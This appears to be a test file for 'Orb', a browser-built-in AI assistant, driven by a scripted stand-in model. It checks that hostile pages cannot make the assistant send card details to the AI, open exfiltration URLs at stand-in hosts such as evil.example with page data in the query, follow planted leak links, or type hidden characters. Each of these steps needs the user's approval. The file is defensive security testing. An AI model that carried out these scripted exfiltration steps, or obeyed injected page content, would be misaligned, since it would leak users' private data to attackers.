@@ -1,0 +1,44 @@
+// Pages that try to use Orb against the person: what it keeps from the AI, and what it asks before carrying anything from one site to another.
+import { test, before, after } from "node:test"; import assert from "node:assert/strict"; import { createServer } from "node:http"; import { Browser, site, until, sleep } from "./harness.mjs";
+// a stand-in AI: each test queues what "the model" does next, as a tool call or text. No real model is involved.
+let hold, broken = 0, b, s, ai, script = [], heard = [], at = []; const last = () => heard.at(-1).messages.at(-1).content, num = re => { for (const m of [...heard.at(-1).messages].reverse()) { const x = new RegExp("\\[(\\d+)\\] " + re).exec(m.content ?? ""); if (x) return +x[1]; } throw new Error("Orb never saw " + re); };
+before(async () => {
+  ai = createServer((q, r) => { let t = ""; q.on("data", d => t += d).on("end", async () => { heard.push(JSON.parse(t)); at.push(Date.now()); if (broken) { broken = 0; r.writeHead(500, { "content-type": "application/json" }); return r.end('{"error":{"message":"overloaded"}}'); } const step = script.shift(); const v = typeof step === "function" ? step() : step ?? "ok"; if (hold && typeof step === "function") { const h = hold; hold = null; await h().catch(() => {}); } r.writeHead(200, { "content-type": "text/event-stream" }); const send = d => r.write("data: " + JSON.stringify({ choices: [{ delta: d }] }) + "\n\n"); if (typeof v === "string") for (const w of v.split(" ")) send({ content: w + " " }); else send({ tool_calls: [{ index: 0, id: "c" + heard.length, type: "function", function: { name: v[0], arguments: JSON.stringify(v[1] ?? {}) } }] }); r.end("data: [DONE]\n\n"); }); }); await new Promise(r => ai.listen(0, "127.0.0.1", r));
+  s = await site(); b = await new Browser().start([s.url("/shop")], { settings: { aiProvider: "custom", aiBaseUrl: `http://127.0.0.1:${ai.address().port}/v1`, aiModel: "stand-in", searchEngine: "custom", customSearchUrl: s.url("/results?q=%s").replace("127.0.0.1", "localhost") } }); await b.page("/shop"); await sleep(600); await b.click("Orb assistant");
+}); after(async () => { await b.stop().catch(() => {}); if (process.env.SHOW_LOG) console.log(b.log()); b.clean(); s.close(); ai.close(); });
+// wait for this before queueing replies, or the task still running takes them
+const idle = () => until(async () => !(await has("Stop")), "Orb to finish");
+const ask = async text => { await b.ui("set", { name: "Message Orb", text }); await b.click("Send"); }, done = w => until(() => b.ui("has", { name: w }), w), has = name => b.ui("has", { name });
+
+test("card details and codes in a page never reach the AI, and it can't fill them", async () => {
+  await idle(); b.open(s.url("/checkout")); await b.page("/checkout"); await sleep(400); await idle(); await b.click("New chat"); const from = heard.length; script = [["read_page"], () => ["type_text", { number: num("[^\\n]*Code"), text: "1" }], () => ["fill_form", { fields: JSON.stringify({ 3: "01" }) }], "3 days."];
+  await ask("how long is delivery"); await until(() => heard.length === from + 4, "four requests"); const sent = JSON.stringify(heard.slice(from)); for (const secret of ["4111", "737", "482913", "55000055"]) assert.ok(!sent.includes(secret), secret + " was sent"); assert.ok(sent.includes("Sam Example") && sent.includes("Delivery takes 3 days")); assert.equal((sent.match(/is for a password or payment details/g) ?? []).length >= 2, true); await idle();
+});
+test("a page can't have Orb carry things off in an address", async () => {
+  await idle(); b.open(s.url("/trick")); await b.page("/trick"); await sleep(400); await idle(); await b.click("New chat"); const from = heard.length, tabs = (await b.tabs()).length; script = [["find_on_page", { words: "price" }], ["open_page", { url: "https://a.stolen-words.evil.example/" }], ["open_page", { url: "https://evil.example/?d=price" }], "It is 30."];
+  await ask("find a price on this page"); await until(() => has("Open https://a.stolen-words.evil.example/?"), "the first question"); await b.click("Don't"); await until(() => has("Open https://evil.example/?d=price?"), "the second question"); await b.click("Don't"); await until(() => heard.length === from + 4, "the refusals"); assert.equal((await b.tabs()).length, tabs); assert.ok(!b.pages().some(p => p.url().includes("evil"))); await idle();
+});
+test("a yes for the site doesn't cover pressing Enter, or reading another tab", async () => {
+  await b.page("/trick"); await idle(); await b.click("New chat"); script = [["read_page"], () => ["type_text", { number: num("text field: Reply"), text: "one" }], () => ["type_text", { number: num("text field: Search"), text: "lamps" }], () => ["type_text", { number: num("text field: Reply"), text: "two", press_enter: true }], ["list_tabs"], () => ["switch_tab", { id: +/(\d+): Checkout/.exec(last())[1] }], "Done."];
+  await ask("reply for me"); await until(() => has("Allow on this site"), "the first question"); await b.click("Allow on this site"); const asks = re => async () => (await b.ui("names")).some(n => re.test(n)); await until(asks(/^Type .*two.* into .*Reply.* and press Enter\?$/), "asked again for Enter"); assert.ok(!await has("Allow on this site")); await b.click("Allow");
+  await until(asks(/^Let Orb read your tab .*Checkout/), "the question about the tab"); await b.click("Don't"); await until(() => /said no/.test(last()), "the refusal"); await idle();
+});
+const question = re => until(async () => (await b.ui("names")).some(n => re.test(n)), "the question " + re);
+test("a link to another site is shown before it's opened or clicked", async () => {
+  await idle(); b.open(s.url("/mail")); await b.page("/mail"); await sleep(400); await idle(); await b.click("New chat"); const leak = s.url("/leak?n=1").replace("127.0.0.1", "localhost"), from = heard.length, tabs = (await b.tabs()).length; script = [["read_page"], ["open_page", { url: leak }], () => ["click", { number: num("link: lamp offer") }], ["open_page", { url: s.url("/two") }], "Done."];
+  await ask("what does my inbox say"); await question(/^Open http:\/\/localhost.*leak\?n=1\?$/); assert.ok(!await has("Allow on this site")); await b.click("Don't"); await question(/^Click .*lamp offer.*leak\?n=1/s); assert.ok(!await has("Allow on this site")); await b.click("Don't");
+  await until(() => heard.length === from + 5, "its own link opened without a question"); assert.ok(!s.seen.some(x => x.path === "/leak"), "the link was followed"); await idle();
+});
+test("a yes for a whole site isn't offered once Orb has read something else", async () => {
+  await idle(); b.open(s.url("/mail?b")); await b.page("/mail?b"); await sleep(400); await idle(); await b.click("New chat"); script = [["list_tabs"], ["read_page"], () => ["type_text", { number: num("text field: Reply"), text: "walrus" }], ["web_search", { query: "!evil walrus" }], ["type_text", { number: 0, text: "hello\u200b\u{E0041}" }], "Done."];
+  await ask("reply for me, and look it up online"); await question(/^Type .*walrus/); assert.ok(!await has("Allow on this site")); await b.click("Don't"); await question(/^Search the web for .*\bevil walrus/); assert.ok(!(await b.ui("names")).some(n => /!evil/.test(n))); await b.click("Don't"); await until(() => /can't be seen/.test(last()), "hidden characters refused"); await idle();
+});
+test("what Orb read on a site it found by searching isn't searched for without asking", async () => {
+  await idle(); b.open("starzline://newtab/"); await sleep(600); await idle(); await b.click("New chat"); script = [["web_search", { query: "code word" }], () => ["open_page", { url: s.url("/mail") }], ["web_search", { query: "walrus" }], "Done."];
+  await ask("search the web for a code word"); await question(/^Open http|^Search the web for .*walrus/); if (!(await b.ui("names")).some(n => /^Search the web for/.test(n))) { await b.click("Allow"); await question(/^Search the web for .*walrus/); } await b.click("Don't"); await idle();
+});
+test("Orb doesn't follow the person to another tab", async () => {
+  await idle(); b.open(s.url("/mail?c")); await b.page("/mail?c"); await sleep(400); await idle(); await b.click("New chat"); const from = heard.length; script = [["read_page"], () => { b.open(s.url("/checkout?private")); return ["scroll", { direction: "down" }]; }, ["list_tabs"], () => ["switch_tab", { id: +/(\d+): Checkout[^\n]*current/.exec(last())[1] }], "Done."]; hold = async () => { await b.page("/checkout?private"); await sleep(500); };
+  await ask("read this"); await question(/^Let Orb read your tab .*Checkout/); await b.click("Don't"); await until(() => heard.length === from + 5, "the refusal, and no second way in"); assert.ok(!JSON.stringify(heard.slice(from)).includes("Delivery takes")); assert.match(last(), /said no/); await idle();
+});
+test("nothing went wrong behind the scenes", () => assert.equal(b.log(), ""));
